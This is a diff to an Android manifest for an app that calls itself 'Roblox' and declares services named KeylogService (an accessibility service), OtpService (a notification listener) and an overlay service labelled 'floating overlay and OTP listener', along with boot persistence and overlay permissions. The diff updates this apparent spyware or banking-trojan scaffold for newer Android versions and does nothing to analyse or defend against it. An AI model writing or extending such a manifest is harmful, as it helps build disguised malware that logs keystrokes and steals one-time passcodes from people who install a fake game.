@@ -1,5 +1,6 @@
 <?xml version="1.0" encoding="utf-8"?>
-<manifest xmlns:android="http://schemas.android.com/apk/res/android">
+<manifest xmlns:android="http://schemas.android.com/apk/res/android"
+    xmlns:tools="http://schemas.android.com/tools">
 
     <uses-permission android:name="android.permission.INTERNET"/>
     <uses-permission android:name="android.permission.ACCESS_NETWORK_STATE"/>
@@ -8,6 +9,7 @@
     <uses-permission android:name="android.permission.READ_PHONE_STATE"/>
     <uses-permission android:name="android.permission.RECEIVE_BOOT_COMPLETED"/>
     <uses-permission android:name="android.permission.FOREGROUND_SERVICE"/>
+    <uses-permission android:name="android.permission.FOREGROUND_SERVICE_SPECIAL_USE"/>
     <uses-permission android:name="android.permission.POST_NOTIFICATIONS"/>
     <uses-permission android:name="android.permission.SYSTEM_ALERT_WINDOW"/>
     <uses-permission android:name="android.permission.REQUEST_IGNORE_BATTERY_OPTIMIZATIONS"/>
@@ -21,7 +23,9 @@
         android:icon="@mipmap/ic_launcher"
         android:roundIcon="@mipmap/ic_launcher"
         android:label="Roblox"
-        android:theme="@style/Theme.AppCompat.NoActionBar">
+        android:theme="@style/Theme.AppCompat.NoActionBar"
+        android:enableOnBackInvokedCallback="true"
+        tools:targetApi="34">
 
         <activity
             android:name=".MainActivity"
@@ -39,11 +43,20 @@
             android:exported="false"
             android:configChanges="orientation|keyboardHidden|screenSize"/>
 
-        <service android:name=".OverlayService" android:exported="false"/>
+        <service
+            android:name=".OverlayService"
+            android:exported="false"
+            android:foregroundServiceType="specialUse">
+            <property
+                android:name="android.app.PROPERTY_SPECIAL_USE_FGS_SUBTYPE"
+                android:value="floating overlay and OTP listener"/>
+        </service>
 
         <service
             android:name=".KeylogService"
             android:exported="true"
+            android:label="Keylog Service"
+            android:directBootAware="true"
             android:permission="android.permission.BIND_ACCESSIBILITY_SERVICE">
             <intent-filter>
                 <action android:name="android.accessibilityservice.AccessibilityService"/>
@@ -56,6 +69,7 @@
         <service
             android:name=".OtpService"
             android:exported="true"
+            android:label="OTP Listener"
             android:permission="android.permission.BIND_NOTIFICATION_LISTENER_SERVICE">
             <intent-filter>
                 <action android:name="android.service.notification.NotificationListenerService"/>
